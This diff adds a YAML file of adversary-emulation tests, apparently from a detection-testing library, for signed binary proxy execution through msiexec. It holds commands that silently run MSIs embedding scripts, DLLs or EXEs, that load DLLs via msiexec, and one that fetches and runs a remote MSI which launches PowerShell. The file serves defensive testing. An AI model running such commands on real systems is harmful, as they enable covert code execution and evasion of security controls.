@@ -1,0 +1,223 @@
+technique_id: T1218.007
+name: 'Signed Binary Proxy Execution: Msiexec'
+platform: windows
+tests:
+- name: Msiexec.exe - Execute Local MSI file with embedded JScript
+  description: Executes an MSI containing embedded JScript code using msiexec.exe
+  command: '#{msi_exe} /q /#{action} "#{msi_payload}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    msi_payload:
+      description: MSI file to execute
+      type: path
+      default: PathToAtomicsFolder\T1218.007\bin\T1218.007_JScript.msi
+    msi_exe:
+      description: MSIExec File Path
+      type: path
+      default: c:\windows\system32\msiexec.exe
+    action:
+      description: 'Specifies the MSI action to perform: i (install), a (admin), j
+        (advertise). The included MSI is designed to support all three action types.
+
+        '
+      type: string
+      default: i
+- name: Msiexec.exe - Execute Local MSI file with embedded VBScript
+  description: Executes an MSI containing embedded VBScript code using msiexec.exe
+  command: '#{msi_exe} /q /#{action} "#{msi_payload}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    msi_payload:
+      description: MSI file to execute
+      type: path
+      default: PathToAtomicsFolder\T1218.007\bin\T1218.007_VBScript.msi
+    msi_exe:
+      description: MSIExec File Path
+      type: path
+      default: c:\windows\system32\msiexec.exe
+    action:
+      description: 'Specifies the MSI action to perform: i (install), a (admin), j
+        (advertise). The included MSI is designed to support all three action types.
+
+        '
+      type: string
+      default: i
+- name: Msiexec.exe - Execute Local MSI file with an embedded DLL
+  description: Executes an MSI containing an embedded DLL using msiexec.exe
+  command: '#{msi_exe} /q /#{action} "#{msi_payload}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    msi_payload:
+      description: MSI file to execute
+      type: path
+      default: PathToAtomicsFolder\T1218.007\bin\T1218.007_DLL.msi
+    msi_exe:
+      description: MSIExec File Path
+      type: path
+      default: c:\windows\system32\msiexec.exe
+    action:
+      description: 'Specifies the MSI action to perform: i (install), a (admin), j
+        (advertise). The included MSI is designed to support all three action types.
+
+        '
+      type: string
+      default: i
+- name: Msiexec.exe - Execute Local MSI file with an embedded EXE
+  description: Executes an MSI containing an embedded EXE using msiexec.exe
+  command: '#{msi_exe} /q /#{action} "#{msi_payload}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    msi_payload:
+      description: MSI file to execute
+      type: path
+      default: PathToAtomicsFolder\T1218.007\bin\T1218.007_EXE.msi
+    msi_exe:
+      description: MSIExec File Path
+      type: path
+      default: c:\windows\system32\msiexec.exe
+    action:
+      description: 'Specifies the MSI action to perform: i (install), a (admin), j
+        (advertise). The included MSI is designed to support all three action types.
+
+        '
+      type: string
+      default: i
+- name: WMI Win32_Product Class - Execute Local MSI file with embedded JScript
+  description: Executes an MSI containing embedded JScript code using the WMI Win32_Product
+    class
+  command: 'Invoke-CimMethod -ClassName Win32_Product -MethodName #{action} -Arguments
+    @{ PackageLocation = ''#{msi_payload}'' }
+
+    '
+  cleanup: ''
+  input_arguments:
+    msi_payload:
+      description: MSI file to execute
+      type: path
+      default: PathToAtomicsFolder\T1218.007\bin\T1218.007_JScript.msi
+    action:
+      description: 'Specifies the MSI action to perform: Install, Admin, Advertise.
+        The included MSI is designed to support all three action types.
+
+        '
+      type: string
+      default: Install
+- name: WMI Win32_Product Class - Execute Local MSI file with embedded VBScript
+  description: Executes an MSI containing embedded VBScript code using the WMI Win32_Product
+    class
+  command: 'Invoke-CimMethod -ClassName Win32_Product -MethodName #{action} -Arguments
+    @{ PackageLocation = ''#{msi_payload}'' }
+
+    '
+  cleanup: ''
+  input_arguments:
+    msi_payload:
+      description: MSI file to execute
+      type: path
+      default: PathToAtomicsFolder\T1218.007\bin\T1218.007_VBScript.msi
+    action:
+      description: 'Specifies the MSI action to perform: Install, Admin, Advertise.
+        The included MSI is designed to support all three action types.
+
+        '
+      type: string
+      default: Install
+- name: WMI Win32_Product Class - Execute Local MSI file with an embedded DLL
+  description: Executes an MSI containing an embedded DLL using the WMI Win32_Product
+    class
+  command: 'Invoke-CimMethod -ClassName Win32_Product -MethodName #{action} -Arguments
+    @{ PackageLocation = ''#{msi_payload}'' }
+
+    '
+  cleanup: ''
+  input_arguments:
+    msi_payload:
+      description: MSI file to execute
+      type: path
+      default: PathToAtomicsFolder\T1218.007\bin\T1218.007_DLL.msi
+    action:
+      description: 'Specifies the MSI action to perform: Install, Admin, Advertise.
+        The included MSI is designed to support all three action types.
+
+        '
+      type: string
+      default: Install
+- name: WMI Win32_Product Class - Execute Local MSI file with an embedded EXE
+  description: Executes an MSI containing an embedded EXE using the WMI Win32_Product
+    class
+  command: 'Invoke-CimMethod -ClassName Win32_Product -MethodName #{action} -Arguments
+    @{ PackageLocation = ''#{msi_payload}'' }
+
+    '
+  cleanup: ''
+  input_arguments:
+    msi_payload:
+      description: MSI file to execute
+      type: path
+      default: PathToAtomicsFolder\T1218.007\bin\T1218.007_EXE.msi
+    action:
+      description: 'Specifies the MSI action to perform: Install, Admin, Advertise.
+        The included MSI is designed to support all three action types.
+
+        '
+      type: string
+      default: Install
+- name: Msiexec.exe - Execute the DllRegisterServer function of a DLL
+  description: 'Loads a DLL into msiexec.exe and calls its DllRegisterServer function.
+    Note: the DLL included in the "bin" folder is only built for 64-bit, so this won''t
+    work on a 32-bit OS.'
+  command: '#{msi_exe} /y "#{dll_payload}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    dll_payload:
+      description: DLL to execute that has an implemented DllRegisterServer function
+      type: path
+      default: PathToAtomicsFolder\T1218.007\bin\MSIRunner.dll
+    msi_exe:
+      description: MSIExec File Path
+      type: path
+      default: c:\windows\system32\msiexec.exe
+- name: Msiexec.exe - Execute the DllUnregisterServer function of a DLL
+  description: 'Loads a DLL into msiexec.exe and calls its DllUnregisterServer function.
+    Note: the DLL included in the "bin" folder is only built for 64-bit, so this won''t
+    work on a 32-bit OS.'
+  command: '#{msi_exe} /z "#{dll_payload}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    dll_payload:
+      description: DLL to execute that has an implemented DllUnregisterServer function
+      type: path
+      default: PathToAtomicsFolder\T1218.007\bin\MSIRunner.dll
+    msi_exe:
+      description: MSIExec File Path
+      type: path
+      default: c:\windows\system32\msiexec.exe
+- name: Msiexec.exe - Execute Remote MSI file
+  description: Execute arbitrary MSI file retrieved remotely. Less commonly seen in
+    application installation, commonly seen in malware execution. The MSI executes
+    a built-in JScript payload that launches powershell.exe.
+  command: '#{msi_exe} /q /i "#{msi_payload}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    msi_payload:
+      description: MSI file to execute
+      type: string
+      default: https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1218.007/bin/T1218.007_JScript.msi
+    msi_exe:
+      description: MSIExec File Path
+      type: path
+      default: c:\windows\system32\msiexec.exe
